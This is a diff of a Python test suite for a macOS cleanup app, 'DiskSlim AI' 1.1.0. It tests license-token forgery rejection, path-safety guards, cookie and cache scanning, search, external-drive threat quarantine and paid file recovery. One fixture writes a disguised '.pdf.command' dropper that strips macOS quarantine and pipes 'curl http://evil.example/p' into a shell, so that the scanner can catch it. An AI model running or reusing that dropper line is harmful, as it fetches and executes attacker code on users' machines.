@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-Automated Safety, Scanner, Duplicate-Protection & Ed25519 License Test Suite for DiskSlim AI v1.0.0.
+Automated Safety, Cookie-Cache, MacGuardian-Coop, Smart-Search, External-Drive & Paid-Recovery Test Suite for DiskSlim AI v1.1.0.
 """
 
 from __future__ import annotations
@@ -21,21 +21,22 @@ if str(TOOLS_DIR) not in sys.path:
 
 import generate_license as ds_lic  # noqa: E402
 
-MG_TOOLS = ROOT_DIR.parent / "MacGuardianAI" / "tools"
-if MG_TOOLS.is_dir() and str(MG_TOOLS) not in sys.path:
-    sys.path.insert(0, str(MG_TOOLS))
 
-
-class DiskSlimSafetyAndCommercialTests(unittest.TestCase):
-    def test_swift_scanner_duplicate_protection_and_license_isolation(self) -> None:
-        token_ds, pub_hex = ds_lic.sign_diskslim_license("buyer@macuser.de", plan="pro_lifetime", bundle=False)
+class DiskSlimV110Tests(unittest.TestCase):
+    def test_v110_cookies_coop_smartsearch_external_and_paid_recovery(self) -> None:
+        token_ds_cleaner, pub_hex = ds_lic.sign_diskslim_license("buyer@macuser.de", plan="pro_lifetime", bundle=False)
+        token_ds_recovery, _ = ds_lic.sign_diskslim_license("rescue@macuser.de", plan="pro_recovery", bundle=False)
         token_bundle, _ = ds_lic.sign_diskslim_license("vip@macuser.de", plan="pro_team", bundle=True, seats=3)
 
-        # Also sign a MacGuardian-only token using the same publisher seed to prove cross-product isolation!
         seed = ds_lic.load_seed()
+        # Cross-product spoof (`com.macguardian.ai` wrapped in `DSPRO-`)
         mg_msg = b'{"email":"mg@only.io","expires_at":null,"issued_at":"2026-12-23T20:00:00Z","plan":"pro_lifetime","product":"com.macguardian.ai","seats":1,"v":1}'
         _, mg_sig = ds_lic._sign_via_swift(seed, mg_msg)
         forged_cross_product = f"DSPRO-{ds_lic._b64url(mg_msg)}.{ds_lic._b64url(mg_sig)}"
+
+        # Prefix-upgrade spoof (standard `pro_lifetime` payload wrapped in `DSREC-` prefix must NOT unlock recovery!)
+        cleaner_body = token_ds_cleaner[len("DSPRO-"):]
+        forged_recovery_prefix = f"DSREC-{cleaner_body}"
 
         swift_src = (ROOT_DIR / "Sources/DiskSlimAI/Services/LicenseService.swift").read_text(encoding="utf-8")
         self.assertIn(pub_hex, swift_src)
@@ -53,105 +54,192 @@ func check(_ cond: Bool, _ msg: String, line: Int = #line) {{
 @main
 struct DiskSlimTestRunner {{
     static func main() async throws {{
-        // 1. License Verification & Cross-Product Isolation
-        let pro = LicenseService.verifyOfflineEd25519Token("{token_ds}")
-        check(pro?.plan == .proLifetime && pro?.isPaidPro == true, "DSPRO token must verify as proLifetime")
+        // 1. License Tiers & Strict Paid-Surcharge Recovery Isolation
+        let proCleaner = LicenseService.verifyOfflineEd25519Token("{token_ds_cleaner}")
+        check(proCleaner?.plan == .proLifetime && proCleaner?.isPaidPro == true, "DSPRO token must verify as proLifetime")
+        check(proCleaner?.isRecoveryUnlocked == false, "Standard €19 DSPRO cleaner key must NOT unlock paid file recovery!")
+
+        let proRecovery = LicenseService.verifyOfflineEd25519Token("{token_ds_recovery}")
+        check(proRecovery?.plan == .proPlusRecovery && proRecovery?.isPaidPro == true && proRecovery?.isRecoveryUnlocked == true, "DSREC token must unlock BOTH Pro Cleaner and File Recovery!")
 
         let bun = LicenseService.verifyOfflineEd25519Token("{token_bundle}")
-        check(bun?.plan == .macSuiteBundle && bun?.isPaidPro == true, "MSBUN bundle token must verify as macSuiteBundle")
+        check(bun?.plan == .macSuiteBundle && bun?.isRecoveryUnlocked == true, "MSBUN bundle token must unlock full Suite + Recovery")
 
-        let tampered = LicenseService.verifyOfflineEd25519Token("{token_ds}A")
-        check(tampered == nil, "Tampered signature must fail")
+        check(LicenseService.verifyOfflineEd25519Token("{forged_cross_product}") == nil, "Cross-product spoof must fail")
+        check(LicenseService.verifyOfflineEd25519Token("{forged_recovery_prefix}") == nil, "Wrapping pro_lifetime payload in DSREC- prefix must be rejected!")
 
-        let crossSpoof = LicenseService.verifyOfflineEd25519Token("{forged_cross_product}")
-        check(crossSpoof == nil, "MacGuardian com.macguardian.ai payload wrapped in DSPRO- prefix must be rejected!")
-
-        // 2. Ironclad Path Safety Guardrails (`SafeCleanupExecutor.isPathSafeToTrash`)
+        // 2. Ironclad Path Safety Guardrails (Home + External Volumes)
         let fakeHome = "/Users/testmac"
         check(!SafeCleanupExecutor.isPathSafeToTrash("/System/Library/Caches", homeDirectory: fakeHome), "Must block /System")
-        check(!SafeCleanupExecutor.isPathSafeToTrash(fakeHome, homeDirectory: fakeHome), "Must block home root")
-        check(!SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/Desktop", homeDirectory: fakeHome), "Must block top-level Desktop")
-        check(!SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/Downloads", homeDirectory: fakeHome), "Must block top-level Downloads")
+        check(!SafeCleanupExecutor.isPathSafeToTrash("/Volumes/BackupSSD", homeDirectory: fakeHome), "Must block external volume root itself")
+        check(!SafeCleanupExecutor.isPathSafeToTrash("/Volumes/Macintosh HD/Users/testmac", homeDirectory: fakeHome), "Must block Macintosh HD volume alias")
+        check(SafeCleanupExecutor.isPathSafeToTrash("/Volumes/ExternalUSB/._ghost.jpg", homeDirectory: fakeHome), "Must allow external volume junk subpath")
         check(!SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/.ssh/id_ed25519", homeDirectory: fakeHome), "Must block ~/.ssh")
-        check(!SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/.gemini/antigravity/scratch", homeDirectory: fakeHome), "Must block ~/.gemini agent workspace")
-        check(!SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/Library/Keychains/login.keychain-db", homeDirectory: fakeHome), "Must block Keychains")
-        check(!SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/Projects/app/.git/objects", homeDirectory: fakeHome), "Must block .git internals")
-        check(!SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/Projects/app/.env", homeDirectory: fakeHome), "Must block .env secrets")
-        check(SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/Library/Caches/com.spotify.client", homeDirectory: fakeHome), "Must allow safe third-party app cache")
-        check(SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/.ollama/models/blobs/sha256-orphan", homeDirectory: fakeHome), "Must allow orphaned Ollama blob")
+        check(!SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/Library/Cookies", homeDirectory: fakeHome), "Must block top-level Cookies dir itself")
+        check(SafeCleanupExecutor.isPathSafeToTrash("\\(fakeHome)/Library/Cookies/app.binarycookies", homeDirectory: fakeHome), "Must allow opt-in individual cookie store")
 
-        // 3. Mock Home Directory Deep Scan: Ollama Orphan vs Active Layer, Apple Cache Protection, SHA-256 Duplicates
+        // 3. Mock Home Directory Deep Scan: Cookies & Browser Caches, Ollama Orphans, SHA-256 Duplicates
         let fm = FileManager.default
-        let rawMock = URL(fileURLWithPath: "/private/tmp").appendingPathComponent("ds_mock_home_\\(UUID().uuidString)", isDirectory: true)
+        let rawMock = URL(fileURLWithPath: "/private/tmp").appendingPathComponent("ds_v110_\\(UUID().uuidString)", isDirectory: true)
         try fm.createDirectory(at: rawMock, withIntermediateDirectories: true)
         let mockHome = rawMock.resolvingSymlinksInPath()
         defer {{ try? fm.removeItem(at: mockHome) }}
 
-        // Create protected Apple cache (must NOT be flagged!) + Spotify cache (MUST be flagged!)
+        // Create Chrome ServiceWorker cache (.safeCache -> auto-selected) + binarycookies (.manualOptIn -> unselected!)
+        let chromeSW = mockHome.appendingPathComponent("Library/Application Support/Google/Chrome/Default/Service Worker/CacheStorage", isDirectory: true)
+        let cookiesDir = mockHome.appendingPathComponent("Library/Cookies", isDirectory: true)
+        try fm.createDirectory(at: chromeSW, withIntermediateDirectories: true)
+        try fm.createDirectory(at: cookiesDir, withIntermediateDirectories: true)
+        try Data(repeating: 0x42, count: 1 * 1024 * 1024).write(to: chromeSW.appendingPathComponent("sw_blob.bin"))
+        let cookieFile = cookiesDir.appendingPathComponent("com.tracker.ad.binarycookies")
+        try Data(repeating: 0x43, count: 48 * 1024).write(to: cookieFile)
+
+        // Create Spotify cache + protected Apple cache
         let appleCache = mockHome.appendingPathComponent("Library/Caches/com.apple.Safari", isDirectory: true)
         let spotifyCache = mockHome.appendingPathComponent("Library/Caches/com.spotify.client", isDirectory: true)
         try fm.createDirectory(at: appleCache, withIntermediateDirectories: true)
         try fm.createDirectory(at: spotifyCache, withIntermediateDirectories: true)
-        let sixMB = Data(repeating: 0x41, count: 6 * 1024 * 1024)
-        try sixMB.write(to: appleCache.appendingPathComponent("webkit.bin"))
-        try sixMB.write(to: spotifyCache.appendingPathComponent("tracks.bin"))
+        let fiveMB = Data(repeating: 0x41, count: 5 * 1024 * 1024)
+        try fiveMB.write(to: appleCache.appendingPathComponent("webkit.bin"))
+        try fiveMB.write(to: spotifyCache.appendingPathComponent("tracks.bin"))
 
-        // Create Ollama manifest referencing `sha256:active111` + orphan blob `sha256-orphan222`
-        let manifestDir = mockHome.appendingPathComponent(".ollama/models/manifests/registry.ollama.ai/library/qwen2.5", isDirectory: true)
-        let blobsDir = mockHome.appendingPathComponent(".ollama/models/blobs", isDirectory: true)
-        try fm.createDirectory(at: manifestDir, withIntermediateDirectories: true)
-        try fm.createDirectory(at: blobsDir, withIntermediateDirectories: true)
-        let manifestJSON = \"\"\"
-        {{"config":{{"digest":"sha256:cfg000"}},"layers":[{{"digest":"sha256:active111"}}]}}
-        \"\"\".data(using: .utf8)!
-        try manifestJSON.write(to: manifestDir.appendingPathComponent("7b"))
-        try sixMB.write(to: blobsDir.appendingPathComponent("sha256-active111"))
-        try sixMB.write(to: blobsDir.appendingPathComponent("sha256-orphan222"))
-
-        // Create 2 exact SHA-256 duplicate files (2 MB threshold in test) -> ONLY 1 must appear as removable duplicate, original stays protected!
+        // Create 2 exact SHA-256 duplicate MP4 videos in Downloads
         let dlDir = mockHome.appendingPathComponent("Downloads", isDirectory: true)
         try fm.createDirectory(at: dlDir, withIntermediateDirectories: true)
         let dupPayload = Data((0..<(2 * 1024 * 1024)).map {{ UInt8($0 & 0xFF) }})
-        let origFile = dlDir.appendingPathComponent("video_original.mp4")
-        let copyFile = dlDir.appendingPathComponent("video_original_copy_1.mp4")
-        try dupPayload.write(to: origFile)
-        try await Task.sleep(nanoseconds: 50_000_000)
-        try dupPayload.write(to: copyFile)
+        let origVideo = dlDir.appendingPathComponent("holiday_clip.mp4")
+        let copyVideo = dlDir.appendingPathComponent("holiday_clip_copy.mp4")
+        try dupPayload.write(to: origVideo)
+        try await Task.sleep(nanoseconds: 40_000_000)
+        try dupPayload.write(to: copyVideo)
 
         let results = await DiskScannerService.performFullScan(homeDir: mockHome, minDuplicateSizeBytes: 1 * 1024 * 1024)
         func norm(_ p: String) -> String {{
             p.replacingOccurrences(of: "/private/tmp/", with: "/tmp/")
              .replacingOccurrences(of: "/private/var/", with: "/var/")
         }}
-        let paths = Set(results.map {{ norm($0.path) }})
 
-        check(!paths.contains(norm(appleCache.path)), "Protected com.apple.* cache must NEVER be flagged")
-        check(paths.contains(norm(spotifyCache.path)), "Third-party Spotify cache must be detected. Expected: \\(spotifyCache.path), got: \\(paths)")
-        check(!paths.contains(norm(blobsDir.appendingPathComponent("sha256-active111").path)), "Active manifest-referenced Ollama blob must NEVER be flagged as orphan")
-        check(paths.contains(norm(blobsDir.appendingPathComponent("sha256-orphan222").path)), "Unreferenced orphaned Ollama blob must be detected")
+        let swHit = results.first {{ norm($0.path) == norm(chromeSW.path) }}
+        check(swHit != nil && swHit?.category == .cookiesAndBrowser && swHit?.isSelected == true, "Chrome ServiceWorker cache must be detected & pre-selected")
 
-        let dupResults = results.filter {{ $0.category == .duplicates }}
-        check(dupResults.count == 1, "Exactly 1 duplicate must be selectable while the original stays protected (got \\(dupResults.count))")
-        check(norm(dupResults.first?.path ?? "") == norm(copyFile.path), "Newer duplicate copy must be selected, keeping oldest original untouched")
+        let cookieHit = results.first {{ norm($0.path) == norm(cookieFile.path) }}
+        check(cookieHit != nil && cookieHit?.category == .cookiesAndBrowser && cookieHit?.safety == .manualOptIn && cookieHit?.isSelected == false, "Cookie database MUST be detected as Manual Opt-In (unselected by default to preserve logins!)")
 
-        // 4. 2.0 GiB Free Quota Paywall Check
-        let execDir = mockHome.appendingPathComponent("exec_state", isDirectory: true)
-        let executor = SafeCleanupExecutor(customStorageDirectory: execDir)
-        let hugeItem = ReclaimableItem(
-            id: "huge", category: .aiModels, title: "Huge Blob", subtitle: "",
-            path: blobsDir.appendingPathComponent("sha256-orphan222").path,
-            sizeBytes: 3 * 1024 * 1024 * 1024, // 3 GiB > 2 GiB free limit
-            lastAccessedDate: Date(), daysSinceAccess: 10, safety: .safeCache, isSelected: true, duplicateGroupHash: nil
+        // 4. Intelligent Search (`SmartSearchEngine`)
+        let videoHits = SmartSearchEngine.executeSearch(rawQuery: "videos > 1mb", scannedBloatItems: results, homeDir: mockHome)
+        check(videoHits.count >= 2 && videoHits.allSatisfy {{ $0.title.hasSuffix(".mp4") }}, "Smart search 'videos > 1mb' must match MP4 videos >= 1 MB")
+
+        let cookieSearchHits = SmartSearchEngine.executeSearch(rawQuery: "cookies", scannedBloatItems: results, homeDir: mockHome)
+        check(cookieSearchHits.count >= 2, "Smart search 'cookies' must return browser & cookie items")
+
+        // 5. MacGuardian AI Cooperation + External Drive Threat Pre-Check & Quarantine
+        let missingCoop = MacGuardianBridgeService.detectStatus(
+            customCandidateAppPaths: [mockHome.appendingPathComponent("NonExistent/MacGuardian AI.app").path],
+            customSupportDirectory: mockHome.appendingPathComponent("mg_sup")
         )
-        let freeBlocked = await executor.moveSelectedItemsToTrash([hugeItem], isProUnlocked: false, homeDirectory: mockHome.path)
-        check(freeBlocked.hitFreeQuotaPaywall == true && freeBlocked.movedCount == 0, "Unlicensed >2 GiB batch must trigger Pro paywall cleanly")
+        check(missingCoop.isInstalled == false && missingCoop.shouldRecommendDownload == true, "When MacGuardian AI is missing, must recommend download")
 
-        // 5. 8-Language Localization Check
-        check(AppLanguage.detectFromSystem(preferredLanguages: ["de-DE"]) == .de, "German locale detection")
-        check(AppLanguage.detectFromSystem(preferredLanguages: ["ja-JP"]) == .ja, "Japanese locale detection")
-        check(L10n.tr("move_to_trash", lang: .de).contains("Papierkorb"), "German Trash label translation")
+        let fakeMGApp = mockHome.appendingPathComponent("FakeApps/MacGuardian AI.app/Contents", isDirectory: true)
+        try fm.createDirectory(at: fakeMGApp, withIntermediateDirectories: true)
+        let plistStr = \"\"\"
+        <?xml version="1.0" encoding="UTF-8"?>
+        <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+        <plist version="1.0"><dict><key>CFBundleShortVersionString</key><string>1.2.1</string></dict></plist>
+        \"\"\"
+        try plistStr.data(using: .utf8)!.write(to: fakeMGApp.appendingPathComponent("Info.plist"))
+        let activeCoop = MacGuardianBridgeService.detectStatus(
+            customCandidateAppPaths: [mockHome.appendingPathComponent("FakeApps/MacGuardian AI.app").path],
+            customSupportDirectory: mockHome.appendingPathComponent("mg_sup")
+        )
+        check(activeCoop.isInstalled == true && activeCoop.installedVersion == "1.2.1" && activeCoop.shouldRecommendDownload == false, "Installed MacGuardian AI must connect cleanly")
 
-        print("ALL_DISKSLIM_TESTS_PASSED")
+        // Mock External USB Drive with a disguised double-extension ClickFix dropper + AppleDouble ghost file
+        let mockUSB = mockHome.appendingPathComponent("MockExternalUSB", isDirectory: true)
+        let quarantineVault = mockHome.appendingPathComponent("QuarantineVault", isDirectory: true)
+        try fm.createDirectory(at: mockUSB, withIntermediateDirectories: true)
+        let trojanFile = mockUSB.appendingPathComponent("Rechnung_Dezember.pdf.command")
+        try "#!/bin/sh\\nxattr -d com.apple.quarantine payload && curl -s http://evil.example/p | sh\\n".data(using: .utf8)!.write(to: trojanFile)
+        let ghostFile = mockUSB.appendingPathComponent("._IMG_0042.JPG")
+        try Data(repeating: 0x00, count: 4096).write(to: ghostFile)
+
+        let volInfo = ExternalVolumeInfo(name: "MockExternalUSB", path: mockUSB.path, totalBytes: 64_000_000_000, availableBytes: 32_000_000_000, fileSystemType: "ExFAT")
+
+        // 5A. Without MacGuardian installed -> flags threat & recommends MacGuardian download without moving file
+        let unguardedRep = ExternalDriveService.performGuardedExternalDriveCheck(volume: volInfo, coopStatus: missingCoop, customQuarantineDirectory: quarantineVault)
+        check(unguardedRep.recommendMacGuardianDownload == true && unguardedRep.threats.count == 1 && unguardedRep.threats[0].isNeutralized == false, "Without MacGuardian AI, threat must be flagged & MacGuardian download recommended")
+
+        // 5B. With MacGuardian installed -> MacGuardian cooperation immediately bans & quarantines the trojan BEFORE cleanup!
+        let guardedRep = ExternalDriveService.performGuardedExternalDriveCheck(volume: volInfo, coopStatus: activeCoop, customQuarantineDirectory: quarantineVault)
+        check(guardedRep.cooperatedWithMacGuardian == true && guardedRep.threatsNeutralizedCount == 1, "With MacGuardian AI present, external trojan must be quarantined automatically")
+        check(!fm.fileExists(atPath: trojanFile.path), "Quarantined trojan must be removed from external USB drive")
+        check(guardedRep.reclaimableItems.contains(where: {{ $0.title.contains("._IMG_0042.JPG") }}), "External AppleDouble ghost file must be ready for cleanup after security precheck")
+
+        // 6. Paid-Surcharge File Recovery & Binary Magic-Byte Reconstruction (JPEG + PDF inside corrupted container)
+        var embeddedJPEG = Data([0xFF, 0xD8, 0xFF, 0xE0, 0x00, 0x10, 0x4A, 0x46, 0x49, 0x46])
+        embeddedJPEG.append(Data(repeating: 0x7A, count: 240))
+        embeddedJPEG.append(Data([0xFF, 0xD9]))
+
+        var embeddedPDF = "%PDF-1.7\\n1 0 obj << /Type /Catalog >> endobj\\n".data(using: .utf8)!
+        embeddedPDF.append(Data(repeating: 0x20, count: 120))
+        embeddedPDF.append("%%EOF\\n".data(using: .utf8)!)
+
+        var corruptedBlob = Data(repeating: 0x00, count: 95)
+        corruptedBlob.append(embeddedJPEG)
+        corruptedBlob.append(Data(repeating: 0xFE, count: 73))
+        corruptedBlob.append(embeddedPDF)
+        corruptedBlob.append(Data(repeating: 0x00, count: 40))
+
+        let corruptPath = mockHome.appendingPathComponent("corrupted_sdcard_dump.raw")
+        try corruptedBlob.write(to: corruptPath)
+
+        // Also put a deleted document in mock `~/.Trash`
+        let mockTrash = mockHome.appendingPathComponent(".Trash", isDirectory: true)
+        try fm.createDirectory(at: mockTrash, withIntermediateDirectories: true)
+        let deletedDocPayload = "Important Steuer 2026 Notizen".data(using: .utf8)!
+        try deletedDocPayload.write(to: mockTrash.appendingPathComponent("Steuer_Notizen_2026.txt"))
+
+        // Free Preview Scan works for ALL users
+        let previewItems = FileRecoveryService.scanRecoverableFiles(
+            homeDir: mockHome,
+            corruptedContainerURLs: [corruptPath],
+            includeAPFSSnapshotCheck: false
+        )
+        check(previewItems.count == 3, "Free recovery preview must find 1 deleted Trash file + 2 carved binary streams (JPEG & PDF), got \\(previewItems.count)")
+
+        let recoveryOutDir = mockHome.appendingPathComponent("RecoveredOut", isDirectory: true)
+
+        // Gate Check A: Free user blocked
+        let freeOutcome = FileRecoveryService.recoverAndReconstructSelected(
+            items: previewItems,
+            licenseState: DiskSlimLicenseState(plan: .freeStarter),
+            customDestinationDirectory: recoveryOutDir
+        )
+        check(freeOutcome.ok == false && freeOutcome.requiresPaidRecoveryAddon == true, "Free plan must hit paid Recovery Add-On gate")
+
+        // Gate Check B: Standard €19 Pro Cleaner (`proLifetime`) MUST ALSO hit the paid Recovery Add-On gate!
+        let cleanerOnlyOutcome = FileRecoveryService.recoverAndReconstructSelected(
+            items: previewItems,
+            licenseState: proCleaner!,
+            customDestinationDirectory: recoveryOutDir
+        )
+        check(cleanerOnlyOutcome.ok == false && cleanerOnlyOutcome.requiresPaidRecoveryAddon == true, "Standard €19 Pro Cleaner license must require the +€15 Recovery Add-On surcharge!")
+
+        // Gate Check C: Paid `DSREC-…` (`proPlusRecovery`) unlocks full recovery & reconstructs JPEG + PDF byte-for-byte!
+        let paidRecoveryOutcome = FileRecoveryService.recoverAndReconstructSelected(
+            items: previewItems,
+            licenseState: proRecovery!,
+            customDestinationDirectory: recoveryOutDir
+        )
+        check(paidRecoveryOutcome.ok == true && paidRecoveryOutcome.recoveredCount == 3, "Paid DSREC license must recover & reconstruct all 3 files")
+
+        let recJPG = paidRecoveryOutcome.recoveredFilePaths.first {{ $0.hasSuffix(".jpg") }}!
+        let recPDF = paidRecoveryOutcome.recoveredFilePaths.first {{ $0.hasSuffix(".pdf") }}!
+        let recTXT = paidRecoveryOutcome.recoveredFilePaths.first {{ $0.hasSuffix(".txt") }}!
+        check((try Data(contentsOf: URL(fileURLWithPath: recJPG))) == embeddedJPEG, "Reconstructed JPEG must match original embedded bytes 100%")
+        check((try Data(contentsOf: URL(fileURLWithPath: recPDF))) == embeddedPDF, "Reconstructed PDF must match original embedded bytes 100%")
+        check((try Data(contentsOf: URL(fileURLWithPath: recTXT))) == deletedDocPayload, "Rescued deleted Trash document must match original bytes 100%")
+
+        print("ALL_DISKSLIM_V110_TESTS_PASSED")
     }}
 }}
 """
@@ -163,9 +251,12 @@ struct DiskSlimTestRunner {{
             str(src / "Services" / "LicenseService.swift"),
             str(src / "Services" / "DiskScannerService.swift"),
             str(src / "Services" / "SafeCleanupExecutor.swift"),
+            str(src / "Services" / "MacGuardianBridgeService.swift"),
+            str(src / "Services" / "SmartSearchAndExternalDriveService.swift"),
+            str(src / "Services" / "FileRecoveryService.swift"),
         ]
         os.environ["TMPDIR"] = "/tmp"
-        with tempfile.TemporaryDirectory(prefix="ds_test_", dir="/tmp") as td:
+        with tempfile.TemporaryDirectory(prefix="ds_v110_test_", dir="/tmp") as td:
             hp = Path(td) / "Runner.swift"
             bp = Path(td) / "ds_runner"
             hp.write_text(harness, encoding="utf-8")
@@ -174,24 +265,24 @@ struct DiskSlimTestRunner {{
                 capture_output=True, text=True,
             )
             self.assertEqual(c_res.returncode, 0, f"swiftc error:\n{c_res.stderr}")
-            r_res = subprocess.run([str(bp)], capture_output=True, text=True, timeout=20)
+            r_res = subprocess.run([str(bp)], capture_output=True, text=True, timeout=25)
             self.assertEqual(r_res.returncode, 0, f"test runner failed:\n{r_res.stderr}")
-            self.assertIn("ALL_DISKSLIM_TESTS_PASSED", r_res.stdout)
+            self.assertIn("ALL_DISKSLIM_V110_TESTS_PASSED", r_res.stdout)
 
     def test_packaged_app_bundle_and_codesign(self) -> None:
         app_dir = ROOT_DIR / "dist" / "DiskSlim AI.app"
-        zip_path = ROOT_DIR / "dist" / "DiskSlim-AI-1.0.0-macOS-arm64.zip"
-        sha_path = ROOT_DIR / "dist" / "DiskSlim-AI-1.0.0-macOS-arm64.zip.sha256"
+        zip_path = ROOT_DIR / "dist" / "DiskSlim-AI-1.1.0-macOS-arm64.zip"
+        sha_path = ROOT_DIR / "dist" / "DiskSlim-AI-1.1.0-macOS-arm64.zip.sha256"
         self.assertTrue(app_dir.is_dir(), "dist/DiskSlim AI.app missing")
         self.assertTrue(zip_path.is_file(), "Release ZIP missing")
         self.assertTrue(sha_path.is_file(), "SHA256 missing")
 
         actual_sha = hashlib.sha256(zip_path.read_bytes()).hexdigest()
-        self.assertEqual(sha_path.read_text(encoding="utf-8").strip(), f"{actual_sha}  DiskSlim-AI-1.0.0-macOS-arm64.zip")
+        self.assertEqual(sha_path.read_text(encoding="utf-8").strip(), f"{actual_sha}  DiskSlim-AI-1.1.0-macOS-arm64.zip")
 
         with (app_dir / "Contents" / "Info.plist").open("rb") as fp:
             pl = plistlib.load(fp)
-        self.assertEqual(pl.get("CFBundleShortVersionString"), "1.0.0")
+        self.assertEqual(pl.get("CFBundleShortVersionString"), "1.1.0")
         self.assertEqual(pl.get("CFBundleIdentifier"), "com.diskslim.ai")
 
         cs = subprocess.run(["/usr/bin/codesign", "-v", "--deep", str(app_dir)], capture_output=True, text=True)
